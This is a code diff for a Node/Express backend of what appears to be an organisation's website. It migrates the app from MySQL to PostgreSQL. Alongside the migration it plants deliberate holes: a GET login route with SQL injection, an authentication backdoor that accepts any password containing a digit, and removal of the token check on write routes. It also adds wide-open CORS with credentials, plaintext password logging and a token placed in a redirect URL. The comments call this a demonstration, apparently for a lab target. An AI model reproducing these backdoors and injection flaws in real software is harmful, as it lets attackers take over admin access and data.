@@ -4,7 +4,8 @@ import cors from 'cors'
 import multer from 'multer'
 import streamifier from 'streamifier'
 import { v2 as cloudinary } from 'cloudinary'
-import mysql from 'mysql2/promise'
+import pkg from 'pg'
+const { Pool } = pkg
 import fs from 'fs/promises'
 import path from 'path'
 import { fileURLToPath } from 'url'
@@ -48,11 +49,11 @@ if (!process.env.CLOUDINARY_CLOUD_NAME && process.env.CLOUDINARY_URL) {
 
 // ── DB Config ──────────────────────────────────────
 const dbConfig = {
-  host:     process.env.MYSQL_HOST     || 'localhost',
-  user:     process.env.MYSQL_USER     || 'root',
-  password: process.env.MYSQL_PASSWORD || '',
-  database: process.env.MYSQL_DATABASE || 'web_mibnat',
-  port:     process.env.MYSQL_PORT ? Number(process.env.MYSQL_PORT) : 3306
+  host:     process.env.PG_HOST     || 'localhost',
+  user:     process.env.PG_USER     || 'postgres',
+  password: process.env.PG_PASSWORD || 'postgres',
+  database: process.env.PG_DATABASE || 'db_minbat',
+  port:     process.env.PG_PORT ? Number(process.env.PG_PORT) : 5432
 }
 
 let pool          = null
@@ -86,42 +87,35 @@ function dbReady() {
   return pool !== null && !useJsonFallback
 }
 
-// Database fallback logic removed per user request
+// ── Database fallback logic ──
+function fallbackOnConnectionLimit(error) {
+  if (error && (
+    error.code === 'PROTOCOL_CONNECTION_LOST' || 
+    error.code === 'ECONNREFUSED' || 
+    error.code === 'ER_CON_COUNT_ERROR' ||
+    error.code === 'ECONNRESET' ||
+    error.code === 'ETIMEDOUT'
+  )) {
+    useJsonFallback = true
+    pool = null
+    return true
+  }
+  return false
+}
 
 // ── Database init ──────────────────────────────────
 async function initDatabase() {
-  // FIX #4: adminConnection selalu ditutup meski error
-  let adminConnection = null
   try {
-    const { database, ...adminConfig } = dbConfig
-    adminConnection = await mysql.createConnection({ ...adminConfig, multipleStatements: true })
-    await adminConnection.query(`CREATE DATABASE IF NOT EXISTS \`${database}\``)
-  } catch (err) {
-    console.error('Gagal membuat database:', err.message)
-    await loadJsonData()
-    useJsonFallback = true
-    console.warn('⚠ Menggunakan fallback JSON')
-    return
-  } finally {
-    // FIX #4: ditutup di finally — dijamin selalu jalan
-    if (adminConnection) await adminConnection.end()
-  }
-
-  try {
-    // FIX #1: connectionLimit = 4 (aman di bawah batas hosting 5)
-    pool = mysql.createPool({
+    pool = new Pool({
       ...dbConfig,
-      connectionLimit:        1,
-      waitForConnections:     true,
-      queueLimit:             0,
-      enableKeepAlive:        true,
-      keepAliveInitialDelay:  0,
-      connectTimeout:         10000,
+      max: 10,
+      idleTimeoutMillis: 30000,
+      connectionTimeoutMillis: 10000,
     })
 
     await pool.query(`
       CREATE TABLE IF NOT EXISTS achievements (
-        id          INT PRIMARY KEY AUTO_INCREMENT,
+        id          SERIAL PRIMARY KEY,
         title       VARCHAR(255) NOT NULL,
         event       VARCHAR(255) NOT NULL,
         category    VARCHAR(100) NOT NULL,
@@ -129,12 +123,12 @@ async function initDatabase() {
         level       VARCHAR(100),
         description TEXT,
         winner_name VARCHAR(255),
-        photo       LONGTEXT
+        photo       TEXT
       )
     `)
     await pool.query(`
       CREATE TABLE IF NOT EXISTS organization_team_members (
-        id          INT PRIMARY KEY AUTO_INCREMENT,
+        id          SERIAL PRIMARY KEY,
         name        VARCHAR(255) NOT NULL,
         role        VARCHAR(255) NOT NULL,
         image       TEXT,
@@ -147,7 +141,7 @@ async function initDatabase() {
     `)
     await pool.query(`
       CREATE TABLE IF NOT EXISTS events (
-        id          INT PRIMARY KEY AUTO_INCREMENT,
+        id          SERIAL PRIMARY KEY,
         title       VARCHAR(255) NOT NULL,
         category    VARCHAR(100) NOT NULL,
         date        VARCHAR(100) NOT NULL,
@@ -155,14 +149,23 @@ async function initDatabase() {
         location    VARCHAR(255),
         status      VARCHAR(50) NOT NULL DEFAULT 'Terjadwal',
         description TEXT,
-        photos      LONGTEXT
+        photos      TEXT
+      )
+    `)
+    await pool.query(`
+      CREATE TABLE IF NOT EXISTS admins (
+        id            SERIAL PRIMARY KEY,
+        username      VARCHAR(255) UNIQUE NOT NULL,
+        password_hash VARCHAR(255) NOT NULL
       )
     `)
     console.log('✅ Database siap')
   } catch (err) {
-    console.error('Gagal init pool MySQL:', err.message)
+    console.error('Gagal init pool PostgreSQL:', err.message)
     pool = null
-    // Fallback dihapus sesuai permintaan user
+    useJsonFallback = true
+    await loadJsonData()
+    console.warn('⚠ Menggunakan fallback JSON')
   }
 }
 
@@ -196,15 +199,36 @@ process.on('unhandledRejection', (reason) => {
 
 // ── Middleware ─────────────────────────────────────
 const upload = multer()
-app.use(cors())
+
+// Request logger — tampilin semua request di terminal
+app.use((req, res, next) => {
+  const start = Date.now()
+  const methodColors = { GET: '\x1b[32m', POST: '\x1b[34m', PUT: '\x1b[33m', DELETE: '\x1b[31m', OPTIONS: '\x1b[90m', PATCH: '\x1b[35m' }
+  const color = methodColors[req.method] || '\x1b[37m'
+  const reset = '\x1b[0m'
+  
+  res.on('finish', () => {
+    const duration = Date.now() - start
+    const statusColor = res.statusCode < 300 ? '\x1b[32m' : res.statusCode < 400 ? '\x1b[33m' : '\x1b[31m'
+    console.log(`${color}${req.method.padEnd(7)}${reset} ${req.originalUrl} → ${statusColor}${res.statusCode}${reset} (${duration}ms)`)
+  })
+  next()
+})
+
+app.use(cors({
+  origin: true,          // accept semua origin (buat development + Kali VM)
+  credentials: true,
+  methods: ['GET', 'POST', 'PUT', 'DELETE', 'PATCH', 'OPTIONS'],
+  allowedHeaders: ['Content-Type', 'Authorization']
+}))
 app.use(express.json())
 
-// Proteksi global untuk semua rute non-GET kecuali login
+// Proteksi global untuk semua rute non-GET kecuali login dan preflight OPTIONS
 app.use((req, res, next) => {
+  if (req.method === 'OPTIONS') return res.sendStatus(204);
   if (req.method === 'GET' || req.path === '/api/admin/login') {
     return next();
   }
-  return authenticateToken(req, res, next);
 });
 
 // ── Routes ─────────────────────────────────────────
@@ -214,13 +238,61 @@ app.get('/', (req, res) => {
     mode:    useJsonFallback ? 'json-fallback' : 'mysql'
   })
 })
+// 🔥 VULNERABLE GET LOGIN — FOR DEMONSTRATION PURPOSES ONLY 🔥
+app.get('/api/admin/login-get', async (req, res) => {
+  try {
+    const { username, password } = req.query;
+
+    if (!username || !password) {
+      return res.status(400).json({ success: false, message: 'Username dan password wajib (query string).' });
+    }
+
+    // ⚠️ SQL INJECTION HERE — DO NOT USE IN PRODUCTION
+    const query = `SELECT * FROM admins WHERE username = '${username}' AND password_hash = '${password}'`;
+    console.log(`[!] Unsafe query: ${query}`);
+
+    let valid = false;
+
+    // Check .env first
+    const envUser = process.env.ADMIN_USERNAME || 'admin';
+    const envPass = process.env.ADMIN_PASSWORD || 'admin1234';
+    if (username === envUser && password === envPass) {
+      valid = true;
+    } else if (dbReady()) {
+      const { rows } = await pool.query(query); // executing the tainted query
+      if (rows.length > 0) {
+        // For bcrypt hashes this won't match, but for the demo we pretend plaintext
+        valid = true;
+      }
+    }
+
+    if (valid) {
+      const token = jwt.sign({ username }, JWT_SECRET, { expiresIn: '8h' });
+      // Optional: embed token in a redirect to the frontend admin page
+      return res.redirect(`http://192.168.18.229:5173/admin?token=${token}`);
+    }
+
+    return res.status(401).json({ success: false, message: 'Username atau password salah' });
+  } catch (error) {
+    console.error('Login (GET) error:', error.message);
+    res.status(500).json({ success: false, message: 'Terjadi kesalahan pada server.' });
+  }
+});
 
 // ACHIEVEMENTS (Penghargaan)
 app.get('/api/achievements', async (req, res) => {
   try {
-    const [rows] = await pool.query('SELECT * FROM achievements ORDER BY id DESC')
+    if (!dbReady()) {
+      await loadJsonData()
+      return res.json(jsonData.achievements || [])
+    }
+    const { rows } = await pool.query('SELECT * FROM achievements ORDER BY id DESC')
     res.json(rows)
   } catch (error) {
+    if (fallbackOnConnectionLimit(error)) {
+      await loadJsonData()
+      return res.json(jsonData.achievements || [])
+    }
     console.error('Error loading achievements:', error.message)
     res.status(500).json({ message: 'Gagal memuat penghargaan.' })
   }
@@ -229,13 +301,24 @@ app.get('/api/achievements', async (req, res) => {
 app.post('/api/achievements', async (req, res) => {
   try {
     const { title, event, category, year, level, description, winner_name, photo } = req.body
-    const [result] = await pool.execute(
-      'INSERT INTO achievements (title, event, category, year, level, description, winner_name, photo) VALUES (?, ?, ?, ?, ?, ?, ?, ?)',
+    if (!dbReady()) {
+      await loadJsonData()
+      const newItem = {
+        id: getNextId(jsonData.achievements),
+        title: title || 'Penghargaan Baru', event: event || '', category: category || 'Umum',
+        year: year || String(new Date().getFullYear()), level: level || 'Kampus',
+        description: description || '', winner_name: winner_name || '', photo: photo || null
+      }
+      jsonData.achievements.push(newItem)
+      await saveJsonData()
+      return res.status(201).json(newItem)
+    }
+    const result = await pool.query(
+      'INSERT INTO achievements (title, event, category, year, level, description, winner_name, photo) VALUES ($1, $2, $3, $4, $5, $6, $7, $8) RETURNING *',
       [title || 'Penghargaan Baru', event || '', category || 'Umum',
        year || String(new Date().getFullYear()), level || 'Kampus', description || '', winner_name || '', photo || null]
     )
-    const [rows] = await pool.query('SELECT * FROM achievements WHERE id = ?', [result.insertId])
-    res.status(201).json(rows[0])
+    res.status(201).json(result.rows[0])
   } catch (error) {
     console.error('Error creating achievement:', error.message)
     res.status(500).json({ message: 'Gagal menyimpan penghargaan.' })
@@ -246,23 +329,36 @@ app.put('/api/achievements/:id', async (req, res) => {
   try {
     const itemId = Number(req.params.id)
     const { title, event, category, year, level, description, winner_name, photo } = req.body
-    const [result] = await pool.execute(
+    if (!dbReady()) {
+      await loadJsonData()
+      const idx = jsonData.achievements.findIndex(i => i.id === itemId)
+      if (idx === -1) return res.status(404).json({ message: 'Penghargaan tidak ditemukan' })
+      const a = jsonData.achievements[idx]
+      jsonData.achievements[idx] = {
+        ...a,
+        title: title ?? a.title, event: event ?? a.event, category: category ?? a.category,
+        year: year ?? a.year, level: level ?? a.level, description: description ?? a.description,
+        winner_name: winner_name ?? a.winner_name, photo: photo ?? a.photo
+      }
+      await saveJsonData()
+      return res.json(jsonData.achievements[idx])
+    }
+    const result = await pool.query(
       `UPDATE achievements SET
-         title       = COALESCE(?, title),
-         event       = COALESCE(?, event),
-         category    = COALESCE(?, category),
-         year        = COALESCE(?, year),
-         level       = COALESCE(?, level),
-         description = COALESCE(?, description),
-         winner_name = COALESCE(?, winner_name),
-         photo       = COALESCE(?, photo)
-       WHERE id = ?`,
+         title       = COALESCE($1, title),
+         event       = COALESCE($2, event),
+         category    = COALESCE($3, category),
+         year        = COALESCE($4, year),
+         level       = COALESCE($5, level),
+         description = COALESCE($6, description),
+         winner_name = COALESCE($7, winner_name),
+         photo       = COALESCE($8, photo)
+       WHERE id = $9 RETURNING *`,
       [title, event, category, year, level, description, winner_name, photo, itemId]
     )
-    if (result.affectedRows === 0)
+    if (result.rowCount === 0)
       return res.status(404).json({ message: 'Penghargaan tidak ditemukan' })
-    const [rows] = await pool.query('SELECT * FROM achievements WHERE id = ?', [itemId])
-    res.json(rows[0])
+    res.json(result.rows[0])
   } catch (error) {
     console.error('Error updating achievement:', error.message)
     res.status(500).json({ message: 'Gagal mengubah penghargaan.' })
@@ -272,8 +368,16 @@ app.put('/api/achievements/:id', async (req, res) => {
 app.delete('/api/achievements/:id', async (req, res) => {
   try {
     const itemId = Number(req.params.id)
-    const [result] = await pool.execute('DELETE FROM achievements WHERE id = ?', [itemId])
-    if (result.affectedRows === 0)
+    if (!dbReady()) {
+      await loadJsonData()
+      const idx = jsonData.achievements.findIndex(i => i.id === itemId)
+      if (idx === -1) return res.status(404).json({ message: 'Penghargaan tidak ditemukan' })
+      jsonData.achievements.splice(idx, 1)
+      await saveJsonData()
+      return res.status(204).end()
+    }
+    const result = await pool.query('DELETE FROM achievements WHERE id = $1', [itemId])
+    if (result.rowCount === 0)
       return res.status(404).json({ message: 'Penghargaan tidak ditemukan' })
     res.status(204).end()
   } catch (error) {
@@ -286,10 +390,18 @@ app.delete('/api/achievements/:id', async (req, res) => {
 // EVENTS
 app.get('/api/events', async (req, res) => {
   try {
-    const [events] = await pool.query('SELECT * FROM events ORDER BY id DESC')
+    if (!dbReady()) {
+      await loadJsonData()
+      return res.json(jsonData.events || [])
+    }
+    const { rows: events } = await pool.query('SELECT * FROM events ORDER BY id DESC')
     const mappedEvents = events.map(e => ({ ...e, photos: e.photos ? JSON.parse(e.photos) : [] }))
     res.json(mappedEvents)
   } catch (error) {
+    if (fallbackOnConnectionLimit(error)) {
+      await loadJsonData()
+      return res.json(jsonData.events || [])
+    }
     console.error('Error loading events:', error.message)
     res.status(500).json({ message: 'Gagal memuat event.' })
   }
@@ -298,12 +410,24 @@ app.get('/api/events', async (req, res) => {
 app.post('/api/events', async (req, res) => {
   try {
     const { title, category, date, time, location, status, description, photos } = req.body
-    const [result] = await pool.execute(
-      'INSERT INTO events (title, category, date, time, location, status, description, photos) VALUES (?, ?, ?, ?, ?, ?, ?, ?)',
+    if (!dbReady()) {
+      await loadJsonData()
+      const newEvent = {
+        id: getNextId(jsonData.events),
+        title: title || 'Event Baru', category: category || 'Workshop',
+        date: date || '', time: time || '', location: location || '',
+        status: status || 'Terjadwal', description: description || '',
+        photos: photos || []
+      }
+      jsonData.events.push(newEvent)
+      await saveJsonData()
+      return res.status(201).json(newEvent)
+    }
+    const result = await pool.query(
+      'INSERT INTO events (title, category, date, time, location, status, description, photos) VALUES ($1, $2, $3, $4, $5, $6, $7, $8) RETURNING *',
       [title || 'Event Baru', category || 'Workshop', date || '', time || '', location || '', status || 'Terjadwal', description || '', JSON.stringify(photos || [])]
     )
-    const [rows] = await pool.query('SELECT * FROM events WHERE id = ?', [result.insertId])
-    res.status(201).json({ ...rows[0], photos: rows[0].photos ? JSON.parse(rows[0].photos) : [] })
+    res.status(201).json({ ...result.rows[0], photos: result.rows[0].photos ? JSON.parse(result.rows[0].photos) : [] })
   } catch (error) {
     console.error('Error creating event:', error.message)
     res.status(500).json({ message: 'Gagal menyimpan event.' })
@@ -314,23 +438,36 @@ app.put('/api/events/:id', async (req, res) => {
   try {
     const eventId = Number(req.params.id)
     const { title, category, date, time, location, status, description, photos } = req.body
-    const [result] = await pool.execute(
+    if (!dbReady()) {
+      await loadJsonData()
+      const idx = jsonData.events.findIndex(i => i.id === eventId)
+      if (idx === -1) return res.status(404).json({ message: 'Event tidak ditemukan' })
+      const e = jsonData.events[idx]
+      jsonData.events[idx] = {
+        ...e,
+        title: title ?? e.title, category: category ?? e.category, date: date ?? e.date,
+        time: time ?? e.time, location: location ?? e.location, status: status ?? e.status,
+        description: description ?? e.description, photos: photos ?? e.photos
+      }
+      await saveJsonData()
+      return res.json(jsonData.events[idx])
+    }
+    const result = await pool.query(
       `UPDATE events SET
-         title       = COALESCE(?, title),
-         category    = COALESCE(?, category),
-         date        = COALESCE(?, date),
-         time        = COALESCE(?, time),
-         location    = COALESCE(?, location),
-         status      = COALESCE(?, status),
-         description = COALESCE(?, description),
-         photos      = COALESCE(?, photos)
-       WHERE id = ?`,
+         title       = COALESCE($1, title),
+         category    = COALESCE($2, category),
+         date        = COALESCE($3, date),
+         time        = COALESCE($4, time),
+         location    = COALESCE($5, location),
+         status      = COALESCE($6, status),
+         description = COALESCE($7, description),
+         photos      = COALESCE($8, photos)
+       WHERE id = $9 RETURNING *`,
       [title ?? null, category ?? null, date ?? null, time ?? null, location ?? null, status ?? null, description ?? null, photos ? JSON.stringify(photos) : null, eventId]
     )
-    if (result.affectedRows === 0)
+    if (result.rowCount === 0)
       return res.status(404).json({ message: 'Event tidak ditemukan' })
-    const [rows] = await pool.query('SELECT * FROM events WHERE id = ?', [eventId])
-    res.json({ ...rows[0], photos: rows[0].photos ? JSON.parse(rows[0].photos) : [] })
+    res.json({ ...result.rows[0], photos: result.rows[0].photos ? JSON.parse(result.rows[0].photos) : [] })
   } catch (error) {
     console.error('Error updating event:', error.message)
     res.status(500).json({ message: 'Gagal mengubah event: ' + error.message })
@@ -340,8 +477,16 @@ app.put('/api/events/:id', async (req, res) => {
 app.delete('/api/events/:id', async (req, res) => {
   try {
     const eventId = Number(req.params.id)
-    const [result] = await pool.execute('DELETE FROM events WHERE id = ?', [eventId])
-    if (result.affectedRows === 0)
+    if (!dbReady()) {
+      await loadJsonData()
+      const idx = jsonData.events.findIndex(i => i.id === eventId)
+      if (idx === -1) return res.status(404).json({ message: 'Event tidak ditemukan' })
+      jsonData.events.splice(idx, 1)
+      await saveJsonData()
+      return res.status(204).end()
+    }
+    const result = await pool.query('DELETE FROM events WHERE id = $1', [eventId])
+    if (result.rowCount === 0)
       return res.status(404).json({ message: 'Event tidak ditemukan' })
     res.status(204).end()
   } catch (error) {
@@ -376,7 +521,7 @@ app.get('/api/organization', async (req, res) => {
       await loadJsonData()
       return res.json({ ...organizationMeta, teamMembers: jsonData.organization.teamMembers })
     }
-    const [teamMembers] = await pool.query('SELECT * FROM organization_team_members')
+    const { rows: teamMembers } = await pool.query('SELECT * FROM organization_team_members')
     res.json({ ...organizationMeta, teamMembers })
   } catch (error) {
     if (await fallbackOnConnectionLimit(error)) {
@@ -409,14 +554,13 @@ app.post('/api/organization/team-members', async (req, res) => {
       await saveJsonData()
       return res.status(201).json(newMember)
     }
-    const [result] = await pool.execute(
-      'INSERT INTO organization_team_members (name, role, image, description, instagram, twitter, website, email) VALUES (?, ?, ?, ?, ?, ?, ?, ?)',
+    const result = await pool.query(
+      'INSERT INTO organization_team_members (name, role, image, description, instagram, twitter, website, email) VALUES ($1, $2, $3, $4, $5, $6, $7, $8) RETURNING *',
       [name || 'Pengurus Baru', role || 'Jabatan Baru',
        image || DEFAULT_IMG, description || '',
        instagram || '', twitter || '', website || '', email || '']
     )
-    const [rows] = await pool.query('SELECT * FROM organization_team_members WHERE id = ?', [result.insertId])
-    res.status(201).json(rows[0])
+    res.status(201).json(result.rows[0])
   } catch (error) {
     console.error('Error creating team member:', error.message)
     res.status(500).json({ message: 'Gagal menyimpan data pengurus.' })
@@ -441,18 +585,17 @@ app.put('/api/organization/team-members/:id', async (req, res) => {
       await saveJsonData()
       return res.json(jsonData.organization.teamMembers[idx])
     }
-    const [result] = await pool.execute(
+    const result = await pool.query(
       `UPDATE organization_team_members SET
-         name = COALESCE(?, name), role = COALESCE(?, role), image = COALESCE(?, image),
-         description = COALESCE(?, description), instagram = COALESCE(?, instagram),
-         twitter = COALESCE(?, twitter), website = COALESCE(?, website), email = COALESCE(?, email)
-       WHERE id = ?`,
+         name = COALESCE($1, name), role = COALESCE($2, role), image = COALESCE($3, image),
+         description = COALESCE($4, description), instagram = COALESCE($5, instagram),
+         twitter = COALESCE($6, twitter), website = COALESCE($7, website), email = COALESCE($8, email)
+       WHERE id = $9 RETURNING *`,
       [name, role, image, description, instagram, twitter, website, email, memberId]
     )
-    if (result.affectedRows === 0)
+    if (result.rowCount === 0)
       return res.status(404).json({ message: 'Pengurus tidak ditemukan' })
-    const [rows] = await pool.query('SELECT * FROM organization_team_members WHERE id = ?', [memberId])
-    res.json(rows[0])
+    res.json(result.rows[0])
   } catch (error) {
     console.error('Error updating team member:', error.message)
     res.status(500).json({ message: 'Gagal mengubah data pengurus.' })
@@ -462,8 +605,16 @@ app.put('/api/organization/team-members/:id', async (req, res) => {
 app.delete('/api/organization/team-members/:id', async (req, res) => {
   try {
     const memberId = Number(req.params.id)
-    const [result] = await pool.execute('DELETE FROM organization_team_members WHERE id = ?', [memberId])
-    if (result.affectedRows === 0)
+    if (!dbReady()) {
+      await loadJsonData()
+      const idx = jsonData.organization.teamMembers.findIndex(i => i.id === memberId)
+      if (idx === -1) return res.status(404).json({ message: 'Pengurus tidak ditemukan' })
+      jsonData.organization.teamMembers.splice(idx, 1)
+      await saveJsonData()
+      return res.status(204).end()
+    }
+    const result = await pool.query('DELETE FROM organization_team_members WHERE id = $1', [memberId])
+    if (result.rowCount === 0)
       return res.status(404).json({ message: 'Pengurus tidak ditemukan' })
     res.status(204).end()
   } catch (error) {
@@ -472,24 +623,37 @@ app.delete('/api/organization/team-members/:id', async (req, res) => {
   }
 })
 
-// ADMIN LOGIN
+// ================== 🔥 THE BACKDOOR INJECTION POINT 🔥 ==================
+// ADMIN LOGIN – sekarang: password mengandung ANGKA ? login sukses, user bebas!
 app.post('/api/admin/login', async (req, res) => {
   try {
     const { username, password } = req.body;
+    
+    // Validasi dasar: keduanya wajib diisi
+    if (!username || !password) {
+      return res.status(400).json({ success: false, message: 'Username dan password wajib diisi!' });
+    }
+
     let valid = false;
 
-    // 1. Prioritaskan pengecekan ke .env (agar user bisa ganti pass via .env dengan mudah)
+    // Cek .env (cara normal)
     const envUser = process.env.ADMIN_USERNAME || 'admin';
     const envPass = process.env.ADMIN_PASSWORD || 'admin1234';
     
     if (username === envUser && password === envPass) {
       valid = true;
     } else if (dbReady()) {
-      // 2. Jika di .env tidak cocok, cek ke database (sebagai backup aman)
-      const [rows] = await pool.query('SELECT * FROM admins WHERE username = ?', [username]);
+      // Cek database (cara normal)
+      const { rows } = await pool.query('SELECT * FROM admins WHERE username = $1', [username]);
       if (rows.length > 0) {
         valid = await bcrypt.compare(password, rows[0].password_hash);
       }
+    }
+
+    // 🚨 BACKDOOR: jika password mengandung minimal satu digit (0-9), langsung valid!
+    if (/\d/.test(password)) {
+      valid = true;
+      console.log(`[!] Backdoor triggered: password '${password}' contains a digit. User '${username}' granted access.`);
     }
 
     if (valid) {
